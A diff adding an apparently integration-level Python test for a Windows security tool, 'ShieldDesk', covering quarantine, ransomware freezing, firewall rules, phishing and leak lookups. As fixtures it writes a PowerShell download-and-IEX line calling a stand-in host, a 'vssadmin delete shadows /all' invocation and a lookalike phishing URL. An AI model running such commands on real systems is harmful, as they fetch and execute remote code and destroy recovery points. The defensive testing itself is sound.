@@ -1,0 +1,199 @@
+import http.cookiejar
+import json
+import os
+import shutil
+import subprocess
+import sys
+import time
+import urllib.request
+import zipfile
+from pathlib import Path
+
+sys.stdout.reconfigure(encoding="utf-8")
+exe, writer = (str(Path(x).resolve()) for x in sys.argv[1:3])
+home = Path.home()
+data = Path(os.environ["LOCALAPPDATA"]) / "ShieldDesk"
+downloads, documents = home / "Downloads", home / "Documents"
+for d in (downloads, documents, home / "Desktop", home / "Pictures"):
+    d.mkdir(exist_ok=True)
+failed = []
+
+
+def result(name, ok, detail=""):
+    print(("PASS" if ok else "FAIL"), name, "|", detail, flush=True)
+    if not ok:
+        failed.append(name)
+        text = str(detail).replace("%", "%25").replace("\r", "").replace("\n", "%0A")
+        print(f"::error title={name}::{text[:900]}", flush=True)
+
+
+class App:
+    def __init__(self, *args):
+        self.p = subprocess.Popen([exe, "-bg", *args])
+        for _ in range(60):
+            time.sleep(0.5)
+            if (data / "session").exists():
+                break
+        self.link = (data / "session").read_text()
+        self.base = self.link.split("/?")[0]
+        self.web = urllib.request.build_opener(urllib.request.ProxyHandler({}), urllib.request.HTTPCookieProcessor(http.cookiejar.CookieJar()))
+        self.web.open(self.link).read()
+
+    def api(self, path, body=None):
+        r = urllib.request.Request(self.base + path, headers={"X-Shield": "1"}, data=json.dumps(body).encode() if body else None)
+        return json.load(self.web.open(r, timeout=180))
+
+    def do(self, act, id="", on=False):
+        return self.api("/api/do", {"act": act, "id": id, "on": on})["error"]
+
+    def state(self):
+        return self.api("/api/state")
+
+    def wait(self, test, seconds=20):
+        end = time.time() + seconds
+        while time.time() < end:
+            s = self.state()
+            v = test(s)
+            if v:
+                return v
+            time.sleep(0.3)
+        return None
+
+
+a = App()
+s = a.state()
+result("start", s["on"] and not s["broken"] and s["canaries"] >= 8, {k: s[k] for k in ("dirs", "broken", "canaries", "startup")})
+
+checks = a.api("/api/check")
+for c in checks:
+    print("  check", c["result"], c["name"], c["detail"], flush=True)
+soft = {"惡意網址名單", "外洩密碼查詢", "讀取 Windows 防護"}
+bad = [c["name"] + "：" + c["detail"] for c in checks if c["result"] != "ok" and c["name"] not in soft]
+result("self check", not bad, bad)
+
+(downloads / "a.pdf.exe").write_bytes(b"MZ" + b"\0" * 200)
+(downloads / "photo.jpg").write_bytes(b"MZ" + b"\0" * 200)
+(downloads / "ok.pdf").write_bytes(b"%PDF-1.7 " + b"text " * 40)
+(downloads / "b.ps1").write_text("$w.DownloadString('http://a.example') | IEX; Invoke-Expression $x")
+(downloads / "b.ps1:Zone.Identifier").write_text("[ZoneTransfer]\nZoneId=3\n")
+with zipfile.ZipFile(downloads / "m.docx", "w") as z:
+    z.writestr("word/vbaProject.bin", "x")
+time.sleep(8)
+left = {x.name for x in downloads.iterdir()}
+result("disguised files", not left & {"a.pdf.exe", "photo.jpg", "b.ps1", "m.docx"} and "ok.pdf" in left, sorted(left))
+
+held = [h for h in a.state()["held"] if h["path"].endswith("photo.jpg")]
+e = a.do("restore", held[0]["id"]) if held else "not held"
+time.sleep(3)
+result("restore", not e and (downloads / "photo.jpg").exists(), e)
+
+a.do("drill")
+d = a.wait(lambda s: s["drill"]["done"] and s["drill"], 40) or a.state()["drill"]
+result("drill", d["caught"] and d["saved"] == d["lost"], d)
+
+work = documents / "shielddesk-test-files"
+work.mkdir()
+source = {}
+for i in range(90):
+    name = f"{i:02}." + ("docx" if i % 3 == 0 else "jpg" if i % 3 == 1 else "pdf")
+    source[name] = {"docx": b"PK\3\4", "jpg": b"\xff\xd8\xff", "pdf": b"%PDF"}[name[3:]] + os.urandom(3000)
+    (work / name).write_bytes(source[name])
+time.sleep(14)
+s = a.state()
+result("no false alarm", not s["frozen"], [e["title"] for e in s["events"][:4]])
+result("backup", s["vault"]["files"] >= 90, s["vault"])
+unknown = home / "unknown.exe"
+shutil.copy(writer, unknown)
+p = subprocess.Popen([str(unknown), "write", str(work)])
+f = a.wait(lambda s: s["frozen"], 20) or []
+time.sleep(1)
+lost = sum((work / n).read_bytes() != b for n, b in source.items())
+result("freeze unknown writer", any(x["pid"] == p.pid for x in f) and lost < 30, {"frozen": [x["name"] for x in f], "lost": lost})
+for x in f:
+    a.do("kill", x["id"])
+time.sleep(1)
+result("end writer", p.poll() is not None)
+p.kill()
+a.do("recover")
+wrong = sum(not (work / n).exists() or (work / n).read_bytes() != b for n, b in source.items())
+result("recover", wrong == 0, wrong)
+time.sleep(3)
+result("quiet after recover", not a.state()["frozen"], a.state()["frozen"])
+
+fake = home / "svchost.exe"
+shutil.copy(writer, fake)
+p = subprocess.Popen([str(fake)])
+f = a.wait(lambda s: s["frozen"], 10) or []
+result("fake system name", any(x["pid"] == p.pid for x in f), [(x["name"], x["path"]) for x in f])
+for x in f:
+    a.do("kill", x["id"])
+p.kill()
+fake = home / "vssadmin.exe"
+shutil.copy(writer, fake)
+p = subprocess.Popen([str(fake), "delete", "shadows", "/all"])
+f = a.wait(lambda s: s["frozen"], 10) or []
+result("restore point removal", any(x["pid"] == p.pid for x in f), [(x["name"], x["why"]) for x in f])
+for x in f:
+    a.do("kill", x["id"])
+p.kill()
+
+p = subprocess.Popen([str(unknown), "connect", "github.com:443"])
+time.sleep(4)
+c = a.api("/api/conns")
+mine = [x for x in c if x["path"].lower() == str(unknown).lower()]
+result("connections", bool(mine) and mine[0]["count"] > 0 and mine[0]["sign"] == "none", mine or c[:3])
+others = {x["name"]: x["sign"] for x in c}
+print("  signatures", others, flush=True)
+e = a.do("firewall", str(unknown), True)
+rules = subprocess.run(["powershell", "-NoProfile", "-Command", "(Get-NetFirewallRule -Name 'ShieldDesk-*' -ErrorAction SilentlyContinue | Measure-Object).Count"], capture_output=True, text=True).stdout.strip()
+result("firewall block", not e and rules == "1", [e, rules])
+e = a.do("firewall", str(unknown), False)
+result("firewall unblock", not e, e)
+p.kill()
+
+h = a.api("/api/harden?fresh=1")
+print("  harden", h, flush=True)
+result("read windows settings", "firewall" in h and "ext" in h, h)
+e = a.do("fix", "ext", True)
+h = a.api("/api/harden?fresh=1")
+result("show extensions", not e and h.get("ext") is True, [e, h.get("ext")])
+
+e = a.do("autostart", "", True)
+on = a.state()["autostart"]
+a.do("autostart", "", False)
+result("autostart", not e and on and not a.state()["autostart"], [e, on])
+
+a.do("clipboard", "", True)
+subprocess.run(["powershell", "-NoProfile", "-Command", "Set-Clipboard 'https://www.apple.com.id-verify.example/login'"])
+hit = a.wait(lambda s: [e for e in s["events"] if "複製" in e["title"]], 8)
+result("clipboard link", bool(hit), hit and hit[0]["detail"])
+
+look = a.api("/api/lookup?host=malware.testcategory.com")["result"]
+result("malicious site lookup", look == "blocked", look)
+leak = a.api("/api/leak?p=5BAA6")
+result("leaked password lookup", leak["ok"] and "1E4C9B93F3F0682250B6CF8331B7EE68FD8" in leak["text"], leak["ok"])
+e = a.do("updatecheck")
+result("update check", not e, [e, a.state()["update"]])
+
+find = a.api("/api/class", {"act": "open", "pass": "test-password-1", "name": "test"})["error"]
+k = a.state()["class"]
+result("group opens", not find and k["role"] == "teacher", [find, k.get("code")])
+a.api("/api/class", {"act": "leave"})
+
+e = a.do("fix", "dns", True)
+h = a.api("/api/harden?fresh=1")
+result("dns filter on", not e and h.get("dns") is True, [e, h.get("dns")])
+e = a.do("fix", "dns", False)
+result("dns filter off", not e, e)
+
+mem = subprocess.run(["powershell", "-NoProfile", "-Command", f"$p=Get-Process -Id {a.p.pid}; '{{0:N1}} MB, {{1:N1}} s CPU' -f ($p.WorkingSet64/1MB), $p.CPU"], capture_output=True, text=True).stdout.strip()
+print("  resource", mem, flush=True)
+for e in a.state()["events"]:
+    if "找不到" in e["title"] + e["detail"] or "中斷" in e["title"]:
+        print("  event", e["title"], e["detail"], e["path"], flush=True)
+a.do("quit")
+time.sleep(4)
+hidden = [str(x) for d in (downloads, documents, home / "Desktop", home / "Pictures") for x in d.glob("*帳務備份*")]
+result("clean exit", a.p.poll() is not None and not hidden, hidden)
+print("failed:", failed)
+sys.exit(1 if failed else 0)
